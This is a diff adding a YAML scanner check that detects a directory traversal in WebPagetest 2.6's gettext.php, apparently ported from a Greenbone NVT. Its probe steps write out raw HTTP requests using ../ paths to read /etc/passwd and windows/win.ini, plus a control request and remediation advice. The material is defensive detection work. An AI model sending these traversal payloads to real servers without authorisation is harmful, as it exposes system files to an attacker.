@@ -1,0 +1,128 @@
+# WebPagetest <= 2.6 — directory traversal in gettext.php (no CVE)
+#
+# gettext.php of WebPagetest includes the file named by the "file" parameter without restricting the
+# path, so ../ sequences read any local file.
+#
+# Detection (QoD 75, category file-read), for the web root and /webpagetest:
+#   1. GET <dir>/index.php must contain "WebPagetest - Website Performance and Optimization Test"
+#   2. GET <dir>/gettext.php?file=../../../../../../../../../../../etc/passwd (raw HTTP/1.0, so ../ is
+#      sent verbatim) must return a root passwd line "root:<x>:0:0:", or the same request for
+#      windows/win.ini must return its "[fonts]" section. Control: a random non-existent file name must NOT
+#      return either, so servers that answer every request with the same text are not reported.
+# Read-only: the requests name public system files.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_WebPagetest_54442.nasl (GPL-2.0-only).
+# Improvement: absent-file control request (the NASL has none).
+uid: a046cd40-17e4-4c7f-b422-e9c252b65e41
+name: "WebPagetest gettext.php directory traversal"
+description: |
+  The gettext.php script of WebPagetest 2.6 and earlier reads the file named by its file parameter without
+  restricting the path, so an unauthenticated attacker can read arbitrary files such as /etc/passwd.
+
+  The test recognises the WebPagetest front page, then requests gettext.php with a ../ path to /etc/passwd and to
+  windows/win.ini and reports the server when the reply holds the content of one of them. A request for a random
+  non-existent file is sent as a control, so servers that return the same content for every request are not
+  reported. Nothing is changed on the target.
+cves: []
+severity: critical
+category: file-read
+confidence_base: 0.30
+tags: [webpagetest, directory-traversal, file-read, lfi]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ nm: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-fp
+    action: set_var
+    var_name: fp
+    var_value: {status: 0, body: ""}
+    loop:
+      var: item
+      over:
+        - dir: ""
+        - dir: "/webpagetest"
+
+  - id: init-a
+    action: set_var
+    var_name: a
+    var_value: {connected: false, banner: ""}
+
+  - id: init-b
+    action: set_var
+    var_name: b
+    var_value: {connected: false, banner: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: front
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{item.dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: fp
+
+  - id: probe-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{item.dir}}/gettext.php?file=../../../../../../../../../../../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "fp.status == 200 && fp.body.contains(\"WebPagetest - Website Performance and Optimization Test\")"
+    timeout_secs: 10
+    store_as: a
+
+  - id: probe-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{item.dir}}/gettext.php?file=../../../../../../../../../../../windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "fp.status == 200 && fp.body.contains(\"WebPagetest - Website Performance and Optimization Test\")"
+    timeout_secs: 10
+    store_as: b
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{item.dir}}/gettext.php?file=../../../../../../../../../../../etc/{{g.nm}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "fp.status == 200 && fp.body.contains(\"WebPagetest - Website Performance and Optimization Test\")"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let ab = if type_of(a.banner) == "string" { a.banner } else { "" };
+      let bb = if type_of(b.banner) == "string" { b.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let pw = "root:[^:]*:0:0:";
+      let wi = "\\[fonts\\]";
+      let hit_a = egrep(pw, ab) != "";
+      let hit_b = egrep(wi, bb) != "";
+      let ctl_bad = egrep(pw, cb) != "" || egrep(wi, cb) != "";
+      #{ hit: (hit_a || hit_b) && c.connected == true && !ctl_bad, which: if hit_a { "etc/passwd" } else { "windows/win.ini" } }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.which
+    pattern: ".+"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "WebPagetest gettext.php directory traversal"
+        description: "gettext.php returned the content of a local system file for a ../ path, while a request for a random non-existent file did not."
+        remediation: "Upgrade WebPagetest to a release newer than 2.6 and do not expose it to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{item.dir}}/gettext.php?file=../../../../../../../../../../../{{res.which}} returned the file content"
+      stop: true
